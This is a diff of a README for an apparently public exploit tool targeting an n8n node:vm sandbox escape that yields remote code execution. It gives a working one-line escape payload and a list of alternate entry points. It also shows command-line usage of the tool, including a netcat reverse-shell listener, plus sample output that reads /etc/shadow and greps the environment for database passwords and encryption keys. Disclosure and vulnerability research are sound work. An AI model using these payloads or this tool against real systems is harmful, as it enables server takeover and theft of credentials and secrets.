@@ -1,58 +1,116 @@
-🔓 n8n VM Sandbox Escape → Remote Code Execution
-**Disclosure: This vulnerability was reported to the n8n security team. They reviewed it and responded that it does not qualify as a security vulnerability. Since the vendor does not consider this a security issue, this PoC is being published publicly.**
+<div align="center">
 
-n8n sandboxes user code with node:vm + constructor freezing. None of it matters. One property access escapes the entire sandbox.
+# n8n VM Sandbox Escape &rarr; RCE
 
+<img src="https://img.shields.io/badge/n8n-1.70.0--3.6.0-red?style=for-the-badge" alt="Affected">
+<img src="https://img.shields.io/badge/Severity-High%20(CVSS%208.8)-orange?style=for-the-badge" alt="Severity">
+<img src="https://img.shields.io/badge/CWE-94-blue?style=for-the-badge" alt="CWE">
+<img src="https://img.shields.io/badge/Type-VM%20Escape-black?style=for-the-badge" alt="Type">
+
+**Escape the `node:vm` sandbox. Get full RCE on the runner host. One line.**
+
+</div>
+
+> [!WARNING]
+> **Disclosure:** This vulnerability was reported to the n8n security team. They reviewed it and responded that **it does not qualify as a security vulnerability**. Since the vendor does not consider this a security issue, this PoC is being published publicly.
+
+---
+
+## The Bug
+
+n8n sandboxes user code with `node:vm` + prototype hardening + constructor freezing. **None of it matters.**
+
+```javascript
 require.constructor('return process')().mainModule.require('child_process').execSync('id')
-That's it. One line. Full RCE on the runner host.
+```
 
-Affected: n8n 1.70.0 – 3.6.0 (latest)  
+One property access. Full RCE.
 
-💀 The Escape
-  Sandbox (node:vm)                    Host Realm
-  +---------------------+              +---------------------+
-  |                     |  .constructor |                     |
-  |  require -----------+------------->|  Function (host)    |
-  |  Buffer  -----------+------------->|                     |
-  |  setTimeout --------+------------->|  ('return process') |
-  |  TextDecoder -------+------------->|        |            |
-  |  ... 14 objects     |              |        v            |
-  |                     |              |  process.mainModule |
-  |  X frozen Function  |              |  .require('child_   |
-  |  X frozen Object    |              |   process')         |
-  |  X no eval          |              |  .execSync('whoami')|
-  |  X no __proto__     |              |        |            |
-  |                     |              |        v            |
-  |  "Hardened sandbox" |              |     Game Over       |
-  +---------------------+              +---------------------+
-Why it works:
+---
 
-n8n injects 14+ host-realm objects into the sandbox (require, Buffer, setTimeout...)
-.constructor on any of them → host-realm Function (not the frozen sandbox copy)
-Function('return process')() compiles and runs in the host realm
-process.mainModule.require('child_process') bypasses the allowlist entirely
-Every "protection" in the sandbox is irrelevant — they all guard the wrong realm
-🚀 Usage
+## How The Escape Works
+
+```
+ ╔═══════════════════════════╗         ╔═══════════════════════════╗
+ ║     SANDBOX (node:vm)     ║         ║       HOST REALM          ║
+ ║                           ║         ║                           ║
+ ║  require ─────────────────╫── .constructor ──▶ Function (host)  ║
+ ║  Buffer ──────────────────╫── .constructor ──▶       │          ║
+ ║  setTimeout ──────────────╫── .constructor ──▶       │          ║
+ ║  TextDecoder ─────────────╫── .constructor ──▶       │          ║
+ ║  ... (14 objects total)   ║         ║        ▼          ║
+ ║                           ║         ║   process.mainModule      ║
+ ║  ✘ frozen Function        ║         ║   .require('child_process') ║
+ ║  ✘ frozen Object          ║         ║   .execSync('whoami')     ║
+ ║  ✘ no eval                ║         ║        │                  ║
+ ║  ✘ no __proto__           ║         ║        ▼                  ║
+ ║                           ║         ║   ☠ GAME OVER             ║
+ ╚═══════════════════════════╝         ╚═══════════════════════════╝
+```
+
+> [!NOTE]
+> **Why it works:**
+> - n8n injects **14+ host-realm objects** into the sandbox (`require`, `Buffer`, `setTimeout`...)
+> - `.constructor` on any of them returns the **host** `Function` — not the frozen sandbox copy
+> - `Function('return process')()` compiles and runs **in the host realm**
+> - `process.mainModule.require('child_process')` bypasses the allowlist entirely
+> - Every "protection" in the sandbox is irrelevant — **they all guard the wrong realm**
+
+---
+
+## Quick Start
+
+```bash
 pip install requests
-Single Command
+```
+
+<table>
+<tr>
+<td><b>Mode</b></td>
+<td><b>Command</b></td>
+</tr>
+<tr>
+<td>Single Command</td>
+<td>
+
+```bash
 python3 exploit.py --url https://target.com -e user@example.com -p pass --cmd 'id'
-Reverse Shell
-**Terminal 1**
+```
+
+</td>
+</tr>
+<tr>
+<td>Reverse Shell</td>
+<td>
+
+```bash
+# Listener
 nc -lvnp 4444
 
-**Terminal 2**
+# Exploit
 python3 exploit.py --url https://target.com -e user@example.com -p pass \
     --reverse-shell --lhost YOUR_IP --lport 4444
-Interactive Shell
+```
+
+</td>
+</tr>
+<tr>
+<td>Interactive</td>
+<td>
+
+```bash
 python3 exploit.py --url https://target.com -e user@example.com -p pass --interactive
-n8n-rce> whoami
-runner
-n8n-rce> cat /etc/shadow
-root:$6$...
-n8n-rce> env | grep -i secret
-DATABASE_PASSWORD=...
-N8N_ENCRYPTION_KEY=...
-📸 Example
+```
+
+</td>
+</tr>
+</table>
+
+---
+
+## Example Output
+
+```
   ███╗   ██╗ █████╗ ███╗   ██╗    ██████╗  ██████╗███████╗
   ████╗  ██║██╔══██╗████╗  ██║    ██╔══██╗██╔════╝██╔════╝
   ██╔██╗ ██║╚█████╔╝██╔██╗ ██║    ██████╔╝██║     █████╗
@@ -78,9 +136,15 @@ N8N_ENCRYPTION_KEY=...
   Node:      Node v22.12.0
   CWD:       /home/runner
 ============================================================
-🔎 Entry Points
-Any host-realm object works — blocking one doesn't fix it:
+```
 
+---
+
+## All Entry Points
+
+> Blocking one object doesn't fix it — **any** host-realm object escapes:
+
+```javascript
 require.constructor('return process')()       // ✅
 Buffer.constructor('return process')()        // ✅
 setTimeout.constructor('return process')()    // ✅
@@ -91,7 +155,14 @@ TextEncoder.constructor('return process')()   // ✅
 FormData.constructor('return process')()      // ✅
 btoa.constructor('return process')()          // ✅
 atob.constructor('return process')()          // ✅
+```
 
+---
 
-⚠️ Disclaimer
-This tool is for authorized security testing only. Only use against systems you own or have explicit written permission to test.
+<div align="center">
+
+> [!CAUTION]
+> This tool is for **authorized security testing only**.
+> Only use against systems you own or have explicit written permission to test.
+
+</div>
